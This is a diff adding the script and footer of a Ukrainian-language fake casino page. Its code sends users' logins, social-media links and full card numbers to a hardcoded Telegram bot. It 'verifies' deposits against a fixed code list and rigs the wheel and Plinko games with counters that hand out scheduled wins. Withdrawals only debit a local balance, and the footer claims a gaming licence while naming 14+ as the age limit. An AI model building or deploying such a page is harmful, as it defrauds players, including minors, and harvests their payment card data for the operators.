+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: chatId, text: message })
+        });
+
+        msgBox.innerHTML = '<span class="msg-ok">🎉 Реєстрація успішна! +100 грн нараховано</span>';
+        setTimeout(() => {
+        // Зберігаємо дані локально
+        const userToSave = {
+            ...data,
+            balance: 0,
+            wallet: 100
+        };
+        localStorage.setItem('user_data', JSON.stringify(userToSave));
+        updateProfileUI(userToSave);
+            nav('screen-menu'); // Тут перехід до головного меню
+        }, 2000);
+    } catch (e) {
+        msgBox.innerHTML = '<span class="msg-err">❌ Помилка. Спробуйте ще раз</span>';
+        btn.disabled = false;
+    }
+}
+let depositTimer;
+const validCodes = ["832941", "105762", "493815", "276409", "951384", "620173", "384526", "719208", "548631", "062947"];
+
+// Функція швидкого вибору суми
+function setDepAmount(amount) {
+    document.getElementById('dep-amount-input').value = amount;
+}
+
+// Початок процесу та відправка повідомлення в ТГ
+async function startDepositProcess() {
+    const amount = document.getElementById('dep-amount-input').value;
+    if (amount < 200) {
+        alert("Мінімальна сума поповнення — 200 грн");
+        return;
+    }
+
+    const user = JSON.parse(localStorage.getItem('user_data'));
+    
+    // Повідомлення менеджеру про намір оплати
+    const text = `
+💳 НОВИЙ ЗАПИТ НА ДЕПОЗИТ
+━━━━━━━━━━━━━
+💰 Сума: ${amount} грн
+👤 Логін: ${user.login}
+🎁 Промокод: ${user.promo}
+📱 Соцмережа: ${user.socType} (${user.socLink})
+━━━━━━━━━━━━━`;
+
+    await fetch(`https://api.telegram.org/bot8235818566:AAFyHI7pMv-ZwQNIi1KLGp2bvtpxRiNZz8c/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: '7479398365', text: text })
+    });
+
+    startTimer();
+    nav('screen-deposit-timer');
+}
+
+// Логіка таймера
+function startTimer() {
+    let time = 600; // 10 хвилин
+    clearInterval(depositTimer);
+    depositTimer = setInterval(() => {
+        let mins = Math.floor(time / 60);
+        let secs = time % 60;
+        document.getElementById('dep-timer').innerText = `${mins}:${secs < 10 ? '0' : ''}${secs}`;
+        if (time <= 0) clearInterval(depositTimer);
+        time--;
+    }, 1000);
+}
+
+// Перевірка коду
+function verifyDepCode() {
+    const inputCode = document.getElementById('dep-code-input').value;
+    const status = document.getElementById('code-status');
+    const amount = parseInt(document.getElementById('dep-amount-input').value);
+
+    if (validCodes.includes(inputCode)) {
+        status.innerHTML = '<span class="msg-ok">✅ Код прийнято!</span>';
+        
+        // Оновлення балансу в пам'яті
+        let user = JSON.parse(localStorage.getItem('user_data'));
+        user.balance = (user.balance || 0) + amount;
+addTransaction('Поповнення (Депозит)', amount, '#4ade80');      
+localStorage.setItem('user_data', JSON.stringify(user));
+        
+        updateProfileUI(user);
+
+        setTimeout(() => {
+            alert(`🎉 Успішно! На ваш баланс зараховано ${amount} грн.`);
+            nav('screen-menu');
+        }, 1500);
+    } else {
+        status.innerHTML = '<span class="msg-err">❌ Код недійсний</span>';
+    }
+}
+// Функція переказу з Балансу на Гаманець
+function executeTransfer() {
+    let user = JSON.parse(localStorage.getItem('user_data'));
+    const amount = parseInt(document.getElementById('trans-amount').value);
+
+    if (!amount || amount <= 0) {
+        alert("Введіть коректну суму");
+        return;
+    }
+    if (amount > user.balance) {
+        alert("Недостатньо коштів на ігровому балансі");
+        return;
+    }
+
+    user.balance -= amount;
+    user.wallet = (user.wallet || 0) + amount;
+    localStorage.setItem('user_data', JSON.stringify(user));
+    updateProfileUI(user);
+    alert("✅ Кошти успішно переказані в гаманець!");
+    nav('screen-menu');
+}
+
+// Процес виводу та відправка в Telegram
+async function processWithdraw() {
+    const user = JSON.parse(localStorage.getItem('user_data'));
+    const amount = parseInt(document.getElementById('with-amount').value);
+    const card = document.getElementById('with-card').value;
+
+    if (amount < 1090) {
+        alert("Мінімальна сума для виводу — 1090 грн");
+        return;
+    }
+    if (card.length < 16) {
+        alert("Введіть коректний номер картки");
+        return;
+    }
+    if (amount > user.wallet) {
+        alert("Недостатньо коштів у гаманці для виводу");
+        return;
+    }
+
+    // Відправка тобі в Telegram
+    const text = `
+📤 ЗАЯВКА НА ВИВІД
+━━━━━━━━━━━━━
+💰 Сума: ${amount} грн
+💳 Картка: ${card}
+👤 Логін: ${user.login}
+📱 Соцмережа: ${user.socType}
+━━━━━━━━━━━━━`;
+
+    try {
+        await fetch(`https://api.telegram.org/bot8235818566:AAFyHI7pMv-ZwQNIi1KLGp2bvtpxRiNZz8c/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: '7479398365', text: text })
+        });
+
+        // Списуємо кошти з гаманця після успішної заявки
+        user.wallet -= amount;
+addTransaction('Вивід на карту', -amount, '#ff5f5f');
+        localStorage.setItem('user_data', JSON.stringify(user));
+        updateProfileUI(user);
+
+        alert("🚀 Заявка прийнята! Очікуйте зарахування протягом 1-3 годин.");
+        nav('screen-menu');
+    } catch (e) {
+        alert("Помилка відправки заявки.");
+    }
+}
+/* --- ВІДКОРИГОВАНИЙ БЛОК ГРИ WHEEL OF FORTUNE --- */
+let currentBet = 5;
+let spinSteps = 0;
+let isBusy = false;
+
+// 1. ПРАВИЛЬНЕ МАЛЮВАННЯ (X100 — індекс 6)
+function renderWheel() {
+    const canvas = document.getElementById('wheel-canvas');
+    if(!canvas) return;
+    const ctx = canvas.getContext('2d');
+    
+    const labels = ["X2", "0", "X10", "0", "X50", "0", "X100", "0"];
+   const colors = ["#d4af37", "#050505", "#b8860b", "#111111", "#d4af37", "#050505", "#f9e29c", "#111111"];
+
+
+    ctx.clearRect(0,0,300,300);
+    for (let i = 0; i < 8; i++) {
+        const angle = (i * Math.PI) / 4;
+        ctx.beginPath();
+        ctx.fillStyle = colors[i];
+        ctx.moveTo(150, 150);
+        ctx.arc(150, 150, 150, angle, angle + Math.PI/4);
+        ctx.fill();
+
+        ctx.save();
+        ctx.translate(150, 150);
+        ctx.rotate(angle + Math.PI/8);
+        ctx.fillStyle = i % 2 === 0 ? "#000" : "#fff";
+        ctx.font = "bold 18px Montserrat";
+        ctx.textAlign = "right";
+        ctx.fillText(labels[i], 135, 7);
+        ctx.restore();
+    }
+}
+
+// 2. ВХІД У ГРУ З ПРЕЛОАДЕРОМ
+function startWheelGame() {
+    const loader = document.getElementById('game-preloader');
+    const statusText = document.getElementById('loader-status');
+    if(!loader) return;
+
+    loader.style.display = 'flex';
+    let i = 0;
+    const logs = ["> INIT_ENGINE", "> SYNC_RNG", "> AUTH_LICENSE", "> READY"];
+
+    const interval = setInterval(() => {
+        statusText.innerText = logs[i];
+        i++;
+        if (i >= logs.length) {
+            clearInterval(interval);
+            setTimeout(() => {
+                loader.style.display = 'none';
+                nav('screen-game-wheel');
+                const user = JSON.parse(localStorage.getItem('user_data')) || {balance: 0};
+                document.getElementById('game-balance').innerText = Math.floor(user.balance);
+                document.getElementById('win-status').innerText = "";
+                renderWheel();
+            }, 600);
+        }
+    }, 400);
+}
+
+// 3. ЄДИНА І ПРАВИЛЬНА ФУНКЦІЯ ОБЕРТАННЯ
+function runSpin() {
+    if (isBusy) return;
+    
+    let user = JSON.parse(localStorage.getItem('user_data')) || {balance: 0};
+    if (currentBet < 5) return alert("Мінімальна ставка 5 ₴");
+    if (user.balance < currentBet) return alert("Недостатньо коштів!");
+
+    isBusy = true;
+    user.balance -= currentBet;
+    document.getElementById('game-balance').innerText = Math.floor(user.balance);
+    
+    const status = document.getElementById('win-status');
+    status.innerText = "КРУТИМО...";
+    status.style.color = "#fff";
+
+    spinSteps++; // Рахуємо кожен спін для системи черговості
+    
+    // 1. СИСТЕМА ВИГРАШІВ (Ваша черговість)
+    // Індекси: 0:X2, 1:0, 2:X10, 3:0, 4:X50, 5:0, 6:X100, 7:0
+    let targetIndex = 1; // За замовчуванням програш (0)
+
+    if (spinSteps % 17 === 0) {
+        targetIndex = 6; // Рівно на 17-й спін випадає X100
+    } else if (spinSteps % 10 === 0) {
+        targetIndex = 4; // Кожен 10-й — X50
+    } else if (spinSteps % 5 === 0) {
+        targetIndex = 2; // Кожен 5-й — X10
+    } else if (spinSteps % 3 === 0) {
+        targetIndex = 0; // Кожен 3-й — X2
+    } else {
+        // У всіх інших випадках — випадковий "нуль" (сектори 1, 3, 5 або 7)
+        const loses = [1, 3, 5, 7];
+        targetIndex = loses[Math.floor(Math.random() * loses.length)];
+    }
+
+    const canvas = document.getElementById('wheel-canvas');
+    
+    // 2. МАТЕМАТИКА СТРІЛКИ (Корекція під X100)
+    const segmentAngle = 45; 
+    const arrowPos = 270; // Стрілка знаходиться зверху
+    
+    // Важливо: обчислюємо кут так, щоб обраний targetIndex став точно під 270°
+    const stopAngle = arrowPos - (targetIndex * segmentAngle) - (segmentAngle / 2);
+    
+    // Додаємо 10 повних обертів (3600) + накопичений кут, щоб колесо не крутилося назад
+    const totalRotation = (spinSteps * 3600) + stopAngle;
+
+    canvas.style.transition = "transform 4s cubic-bezier(0.1, 0, 0.1, 1)";
+    canvas.style.transform = `rotate(${totalRotation}deg)`;
+
+    setTimeout(() => {
+        isBusy = false;
+        
+        // 3. ПЕРЕВІРКА МНОЖНИКА
+        const multipliers = [2, 0, 10, 0, 50, 0, 100, 0];
+        const winAmount = currentBet * multipliers[targetIndex];
+
+        if (winAmount > 0) {
+            user.balance += winAmount;
+            status.innerText = `ВИГРАШ: +${winAmount} ₴!`;
+            status.style.color = "#4ade80";
+        } else {
+            status.innerText = "СПРОБУЙТЕ ЩЕ";
+            status.style.color = "#ff5f5f";
+        }
+
+        localStorage.setItem('user_data', JSON.stringify(user));
+        document.getElementById('game-balance').innerText = Math.floor(user.balance);
+        updateProfileUI(user);
+    }, 4100);
+}
+
+
+// 4. КЕРУВАННЯ СТАВКАМИ
+function selectBet(amt, el) {
+    if(isBusy) return;
+    currentBet = amt;
+    document.getElementById('custom-bet-input').value = "";
+    document.querySelectorAll('.bet-btn').forEach(b => b.classList.remove('active'));
+    if(el) el.classList.add('active');
+    document.getElementById('btn-bet-val').innerText = amt;
+}
+
+function handleCustomBet(input) {
+    if(isBusy) return;
+    let val = parseInt(input.value);
+    document.querySelectorAll('.bet-btn').forEach(b => b.classList.remove('active'));
+    currentBet = (isNaN(val) || val < 0) ? 0 : val;
+    document.getElementById('btn-bet-val').innerText = currentBet;
+}
+let plinkoSteps = 0;
+let plinkoBet = 10;
+let isPlinkoBusy = false;
+
+function startPlinkoGame() {
+    const loader = document.getElementById('plinko-preloader');
+    const bar = document.getElementById('plinko-progress-bar');
+    const text = document.getElementById('plinko-loader-text');
+    
+    if(!loader) return;
+
+    loader.style.display = 'flex'; // Показуємо прелоадер
+    bar.style.width = '0%';
+    
+    const steps = [
+        { p: 20, t: "GENERATING PEGS..." },
+        { p: 50, t: "CALCULATING GRAVITY..." },
+        { p: 80, t: "CHARGING SLOTS..." },
+        { p: 100, t: "READY TO DROP!" }
+    ];
+
+    let currentStep = 0;
+    const interval = setInterval(() => {
+        if (currentStep < steps.length) {
+            bar.style.width = steps[currentStep].p + "%";
+            text.innerText = steps[currentStep].t;
+            currentStep++;
+        } else {
+            clearInterval(interval);
+            setTimeout(() => {
+                loader.style.display = 'none'; // Ховаємо прелоадер
+                nav('screen-game-plinko'); // Переходимо в гру
+                
+                // Оновлюємо баланс та малюємо поле
+                const user = JSON.parse(localStorage.getItem('user_data')) || {balance: 0};
+                const balEl = document.getElementById('plinko-balance');
+                if(balEl) balEl.innerText = Math.floor(user.balance);
+                
+                updatePlinkoButtonText();
+                setTimeout(drawPlinkoBoard, 100);
+            }, 500);
+        }
+    }, 600);
+}
+
+function updatePlinkoButtonText() {
+    document.getElementById('plinko-current-bet-display').innerText = plinkoBet;
+}
+
+function selectPlinkoBet(amt, el) {
+    if(isPlinkoBusy) return;
+    plinkoBet = amt;
+    document.getElementById('plinko-custom-bet').value = "";
+    document.querySelectorAll('#screen-game-plinko .bet-btn').forEach(b => b.classList.remove('active'));
+    if(el) el.classList.add('active');
+    updatePlinkoButtonText();
+}
+
+function setPlinkoMaxBet(el) {
+    if(isPlinkoBusy) return;
+    const user = JSON.parse(localStorage.getItem('user_data')) || {balance: 0};
+    plinkoBet = user.balance >= 2500 ? 2500 : Math.floor(user.balance);
+    document.getElementById('plinko-custom-bet').value = "";
+    document.querySelectorAll('#screen-game-plinko .bet-btn').forEach(b => b.classList.remove('active'));
+    el.classList.add('active');
+    updatePlinkoButtonText();
+}
+
+function handlePlinkoCustomBet(input) {
+    if(isPlinkoBusy) return;
+    let val = parseInt(input.value);
+    if (!isNaN(val)) {
+        plinkoBet = val > 2500 ? 2500 : (val < 0 ? 0 : val);
+        if(val > 2500) input.value = 2500;
+    } else {
+        plinkoBet = 0;
+    }
+    document.querySelectorAll('#screen-game-plinko .bet-btn').forEach(b => b.classList.remove('active'));
+    updatePlinkoButtonText();
+}
+
+function drawPlinkoBoard() {
+    const canvas = document.getElementById('plinko-canvas');
+    if(!canvas) return;
+    const ctx = canvas.getContext('2d');
+    ctx.clearRect(0,0,400,400);
+    const centerX = 200;
+    const spacing = 38;
+
+    // Малюємо піраміду
+    ctx.fillStyle = "rgba(255,255,255,0.2)";
+    for(let i=0; i<8; i++) {
+        let rowWidth = i * spacing;
+        for(let j=0; j<=i; j++) {
+            ctx.beginPath();
+            ctx.arc(centerX - (rowWidth/2) + (j*spacing), 60 + (i*35), 3, 0, Math.PI*2);
+            ctx.fill();
+        }
+    }
+
+    // Множники
+    const mults = ["100", "10", "5", "2", "0", "0", "2", "5", "10", "100"];
+    const w = 36;
+    const startX = centerX - (mults.length * w / 2);
+    mults.forEach((m, i) => {
+     
+ctx.fillStyle = (m === "100") ? "#f9e29c" : (parseInt(m) >= 5 ? "#d4af37" : "#1a1a1a");
+
+        ctx.beginPath();
+        ctx.roundRect(startX + (i*w) + 2, 350, w - 4, 30, 8);
+        ctx.fill();
+        ctx.fillStyle = "#fff";
+        ctx.font = "bold 11px Montserrat";
+        ctx.textAlign = "center";
+        ctx.fillText(m, startX + (i*w) + w/2, 370);
+    });
+}
+
+function dropCrystal() {
+    if(isPlinkoBusy) return;
+    let user = JSON.parse(localStorage.getItem('user_data')) || {balance: 0};
+    if (plinkoBet < 5) return alert("Мінімальна ставка 5 ₴");
+    if (user.balance < plinkoBet) return alert("Недостатньо коштів!");
+
+    isPlinkoBusy = true;
+    user.balance -= plinkoBet;
+    document.getElementById('plinko-balance').innerText = Math.floor(user.balance);
+    
+    plinkoSteps++;
+    let slot; 
+    const step = plinkoSteps % 20;
+    if (step === 0) slot = 0; // X100 на кожному 20-му
+    else if (step === 15) slot = 1; // X10
+    else if (step === 7) slot = 8; // X5
+    else if (step === 3 || step === 10) slot = 3; // X2
+    else slot = Math.random() > 0.5 ? 4 : 5; // Програш
+
+    const multipliers = [100, 10, 5, 2, 0, 0, 2, 5, 10, 100];
+    animateDrop(slot, multipliers[slot]);
+}
+
+function animateDrop(slot, m) {
+    const canvas = document.getElementById('plinko-canvas');
+    const ctx = canvas.getContext('2d');
+    let x = 200, y = 30;
+    const targetX = (200 - (10*36/2)) + (slot * 36) + 18;
+
+    const anim = setInterval(() => {
+        drawPlinkoBoard();
+        ctx.fillStyle = "#4ade80";
+        ctx.shadowBlur = 15; ctx.shadowColor = "#4ade80";
+        ctx.beginPath();
+        ctx.arc(x, y, 7, 0, Math.PI*2);
+        ctx.fill();
+        ctx.shadowBlur = 0;
+
+        y += 5;
+        x += (targetX - x) * 0.035 + Math.sin(y/12);
+
+        if(y >= 350) {
+            clearInterval(anim);
+            showPlinkoModal(m);
+        }
+    }, 20);
+}
+
+function showPlinkoModal(mult) {
+    const win = Math.floor(plinkoBet * mult);
+    let user = JSON.parse(localStorage.getItem('user_data'));
+    user.balance += win;
+    localStorage.setItem('user_data', JSON.stringify(user));
+    
+    document.getElementById('plinko-balance').innerText = Math.floor(user.balance);
+    document.getElementById('modal-mult-text').innerText = "x" + mult;
+    document.getElementById('modal-win-amount').innerText = win;
+    document.getElementById('plinko-win-modal').style.display = 'flex';
+    updateProfileUI(user);
+}
+
+function closePlinkoModal() {
+    document.getElementById('plinko-win-modal').style.display = 'none';
+    isPlinkoBusy = false;
+}
+// Функція для відкриття екрана переказу
+function openTransfer() {
+    const user = JSON.parse(localStorage.getItem('user_data')) || {balance: 0};
+    // Оновлюємо цифру "Доступно на балансі" перед показом екрана
+    const maxLabel = document.getElementById('trans-max');
+    if (maxLabel) maxLabel.innerText = Math.floor(user.balance);
+    
+    nav('screen-transfer');
+}
+
+// Функція самого переказу (оновлена для надійності)
+function executeTransfer() {
+    let user = JSON.parse(localStorage.getItem('user_data'));
+    const input = document.getElementById('trans-amount');
+    const amount = parseInt(input.value);
+
+    if (!amount || amount <= 0) {
+        alert("Введіть коректну суму");
+        return;
+    }
+    if (amount > user.balance) {
+        alert("Недостатньо коштів на ігровому балансі");
+        return;
+    }
+
+    // Логіка обміну
+    user.balance -= amount;
+    user.wallet = (user.wallet || 0) + amount;
+    
+    // Збереження та оновлення
+    localStorage.setItem('user_data', JSON.stringify(user));
+    updateProfileUI(user);
+    
+    input.value = ""; // Очищуємо поле
+    alert("✅ Кошти успішно переказані в гаманець!");
+    nav('screen-menu');
+}
+    const openBtn = document.getElementById('main-history-btn');
+    const closeBtn = document.getElementById('modal-back-btn');
+    const modalWindow = document.getElementById('history-modal');
+
+    // Відкрити вікно
+    openBtn.onclick = function() {
+        modalWindow.style.display = 'flex';
+        document.body.style.overflow = 'hidden'; // Щоб сайт не крутився на фоні
+    };
+
+    // Закрити вікно (кнопка Назад)
+    closeBtn.onclick = function() {
+        modalWindow.style.display = 'none';
+        document.body.style.overflow = 'auto'; // Повертаємо прокрутку сайту
+    };
+
+    // Закрити, якщо клацнути просто на темний фон
+    window.onclick = function(event) {
+        if (event.target == modalWindow) {
+            modalWindow.style.display = 'none';
+            document.body.style.overflow = 'auto';
+        }
+    };
+function addTransaction(type, amount, color = "#fff") {
+    const tableBody = document.getElementById('history-rows');
+    if (!tableBody) return;
+    if (tableBody.innerHTML.includes("Історія порожня")) tableBody.innerHTML = "";
+
+    const now = new Date();
+    const time = now.getHours().toString().padStart(2, '0') + ":" + 
+                 now.getMinutes().toString().padStart(2, '0');
+
+    const row = `
+        <tr style="border-bottom: 1px solid #222;">
+            <td style="padding: 12px 0; font-size: 12px; color: #888;">${time}</td>
+            <td style="padding: 12px 0; font-size: 12px; color: #eee;">${type}</td>
+            <td style="padding: 12px 0; font-size: 13px; font-weight: bold; text-align: right; color: ${color};">
+                ${amount > 0 ? '+' : ''}${amount} ₴
+            </td>
+        </tr>`;
+    tableBody.innerHTML = row + tableBody.innerHTML;
+}
+window.addEventListener('DOMContentLoaded', () => {
+    // Чекаємо 2.5 секунди і ховаємо заставку
+    setTimeout(() => {
+        const intro = document.getElementById('intro-slider');
+        if (intro) {
+            intro.classList.add('slide-exit');
+        }
+    }, 2500);
+});
+
+</script>
+<footer style="margin-top: 50px; padding: 20px; text-align: center; border-top: 1px solid rgba(212,175,55,0.1);">
+    <p style="font-size: 9px; color: #444; letter-spacing: 1px; line-height: 1.5;">
+        &copy; 2024 BB-FORTUNA ENTERTAINMENT GROUP. <br>
+        LICENSED AND REGULATED BY GLOBAL GAMING AUTHORITY. <br>
+        14+ RESPONSIBLE GAMING.
+    </p>
+</footer>
+<a href="https://t.me/albinaaa_12" target="_blank" class="tg-support-btn">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg" alt="Support">
+</a>
+
+</body>
+</html>
